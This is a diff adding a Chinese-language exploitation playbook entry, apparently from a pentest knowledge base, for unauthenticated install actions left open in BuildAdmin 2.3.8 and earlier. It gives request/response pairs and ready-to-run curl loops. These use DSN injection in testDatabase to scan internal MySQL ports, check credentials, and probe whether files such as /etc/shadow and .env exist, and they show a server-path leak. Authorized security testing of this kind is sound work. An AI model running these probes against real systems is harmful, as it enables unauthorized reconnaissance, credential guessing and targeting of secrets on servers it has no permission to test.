@@ -1,0 +1,140 @@
+# BuildAdmin ≤2.3.8 安装完成后残留的未鉴权安装动作
+
+## 0. 先分清两个用例（最容易踩错的地方）
+
+| 状态 | 现象 | 影响面 | 对应条目 |
+|---|---|---|---|
+| public/install.lock **缺失** | 所有 install/* 返回 code=1 业务数据 | baseConfig 写库、commandExecComplete 重置 admin 口令 → 后台接管 | 另一条「install.lock 缺失」条目 |
+| public/install.lock **存在**（install-end）且版本 **≤2.3.8** | baseConfig/commandExecComplete 被锁（code=0 系统已完成安装），但 testDatabase / manualInstall / mvDist 仍 code=1 | 信息泄露 + 受限 SSRF（MySQL 探测）+ 文件存在性 oracle；写面不可达 | **本条** |
+
+判据就一条：`GET /index.php/api/install/baseConfig`
+- `code=0`「系统已完成安装」→ 锁在，走本条；
+- `code=1` 业务数据 → 锁不在，换「install.lock 缺失」那条，收益更大。
+
+## 1. 入口与版本
+
+路由固定：`/index.php/api/install/<method>`，源码 `app/api/controller/Install.php`。
+
+v2.3.8 的守卫分布（逐方法首行）：
+```
+isInstallComplete() 守卫已加：terminal, changePackageManager, envBaseCheck,
+                             envNpmCheck, baseConfig, commandExecComplete
+完全没有守卫（v2.3.8）：      testDatabase, manualInstall, mvDist
+```
+v2.3.9 才给后三个补上 `if ($this->isInstallComplete()) return ...`。
+⇒ 锁在 + 后三个 action 仍返回业务数据 ⇒ 版本 ≤2.3.8。
+
+## 2. 只读定性（四步，安全可重复）
+
+```http
+GET /install.lock HTTP/1.1
+Host: <BA_IP>
+
+HTTP/1.1 200 OK
+Content-Length: 11
+Last-Modified: Tue, 10 Nov 2026 04:20:03 GMT
+
+install-end
+```
+
+```http
+GET /index.php/api/install/baseConfig HTTP/1.1
+Host: <BA_IP>
+
+HTTP/1.1 200 OK
+Content-Length: 140
+
+{"code":0,"msg":"系统已完成安装。如果需要重新安装，请先删除 public/install.lock 文件","time":...,"data":null}
+```
+`commandExecComplete` 同文案 —— 说明写面（改 config/DB、重置 admin 口令）确实被锁挡住，别在这上面继续投入。
+
+```http
+GET /index.php/api/install/manualInstall HTTP/1.1
+Host: <BA_IP>
+
+HTTP/1.1 200 OK
+Content-Length: 96
+
+{"code":1,"msg":"","time":...,"data":{"webPath":"/www/wwwroot/<vhost>/web"}}
+```
+泄露：服务器绝对路径 + 站点 vhost 名 + 前端根目录（也就是 mvDist 的移动目标）。
+
+```http
+GET /index.php/api/install/testDatabase HTTP/1.1
+Host: <BA_IP>
+
+HTTP/1.1 200 OK
+Content-Length: 121
+
+{"code":0,"msg":"数据库连接失败：SQLSTATE[HY000] [2002] No such file or directory","time":...,"data":null}
+```
+GET/POST 均可，空 body 也会真的去连一次库。
+
+## 3. testDatabase：DSN 注入 → 内网 MySQL 探测 + 文件存在性 oracle
+
+v2.3.8 实现把请求参数直接拼进 PDO DSN（形如
+`mysql:host={hostname};port={hostport};dbname={database}`），异常原文经 SQLSTATE 回显。
+
+参数名：`hostname` / `hostport` / `username` / `password` / `database`。
+
+判读表（同一站点实测的三类回显）：
+
+| 请求 body | 回显 | 结论 |
+|---|---|---|
+| 空 body | `[2002] No such file or directory` | host 为空 → 回落 php 默认 unix socket |
+| `hostname=127.0.0.1&hostport=3306` | `[2002] Connection refused` | 端口未监听/被拒 |
+| `hostname=<内网IP>&hostport=<port>` | `Connection refused` / 超时 / `Access denied for user` | **逐端口区分开放/过滤/协议层已通** |
+| `hostname=localhost;unix_socket=/etc/passwd&hostport=` | `[2002] Permission denied` | 路径**存在**但非 socket |
+| `hostname=localhost;unix_socket=/no/such/sock&hostport=` | `[2002] No such file or directory` | 路径**不存在** |
+
+两类价值：
+1. **受限 SSRF / 内网测绘**：任意 `host:port` 的 MySQL 握手由 Web 服务器代发。`Access denied`（服务端确实走到认证阶段）与 `Connection refused` / 超时 可区分，等于一个 MySQL 专用端口扫描器；带上 `username/password` 还能顺手验证口令强度（返回 Access denied = 用户名存在但密码错，返回 unknown database/handshake 相关 = 凭据可能有效但库名错）。
+2. **任意文件路径存在性 oracle**：`unix_socket` 注入后，`Permission denied` ≈ 存在、`No such file or directory` ≈ 不存在。可用来确认配置文件、备份、`.env`、私钥、日志路径是否存在，为下一步取文件定目标。
+
+配套循环（只探授权网段，≥1s/请求）：
+```bash
+T=http://<BA_IP>/index.php/api/install/testDatabase
+for h in 127.0.0.1 10.0.0.1 172.16.0.1; do
+  for p in 3306 3307 13306; do
+    printf '%-14s:%-6s ' "$h" "$p"
+    curl -sS --noproxy '*' -X POST "$T" \
+      -H 'Content-Type: application/x-www-form-urlencoded' \
+      --data "hostname=$h&hostport=$p" | head -c 200; echo
+    sleep 1
+  done
+done
+```
+
+文件 oracle：
+```bash
+T=http://<BA_IP>/index.php/api/install/testDatabase
+for f in /etc/passwd /etc/shadow /www/wwwroot/<vhost>/.env /www/server/mysql/mysql.sock; do
+  printf '%-45s ' "$f"
+  curl -sS --noproxy '*' -X POST "$T" \
+    -H 'Content-Type: application/x-www-form-urlencoded' \
+    --data-urlencode "hostname=localhost;unix_socket=$f" --data 'hostport=' | head -c 200; echo
+  sleep 1
+done
+```
+
+## 4. mvDist（无守卫，但别执行）
+
+源码行为：把 `root/web/dist` 移动到 `root/public`，会删改线上前端资源，属破坏性操作。本条只记录「该 action 在锁后仍可调用」这一事实，**不在任何窗口执行**。
+
+## 5. 版本归因（怎么证明不是新版本）
+
+离线取同版本源码包，逐行 diff `app/api/controller/Install.php`：
+- 2.3.8：`testDatabase` / `manualInstall` / `mvDist` 方法体首行没有任何守卫；
+- 2.3.9：三者首行均加 `isInstallComplete()`。
+
+再用响应矩阵交叉（9 个 action 的 code/msg/字节数）与两份源码逐一比对，只有 2.3.8 全部吻合。
+
+## 6. 常见失败原因
+
+- `baseConfig` 返回 `code=1` → 锁不在，不是本题，改打「install.lock 缺失」用例（写面全开）。
+- `manualInstall`/`testDatabase` 也返回「系统已完成安装」→ 版本 ≥2.3.9，本条不成立，收手。
+- 全站 404 / 空 body → Host 与 web root 不匹配（同 IP 多站点），用真实 vhost 名加 `--resolve` 或改 Host 头。
+- 200 但内容是 HTML/代理页 → 本地 HTTP 代理介入，必须 `curl --noproxy '*'`。
+- testDatabase 无论传什么都返回同一个固定错误 → 参数名不是 `hostname/hostport`（不同分支/魔改版可能叫 `host/port`），先从报错文案或前端 install 页面 JS 里确认真实字段名。
+- PHP `display_errors=off` 或异常被包装 → 只剩 `数据库连接失败：` 前缀，没有 SQLSTATE 原文，此时 oracle 分辨率下降，只能做粗判。
+- 探测会在目标 MySQL / PHP error log 留痕，且可能触发 WAF/风控；控制频率与范围。
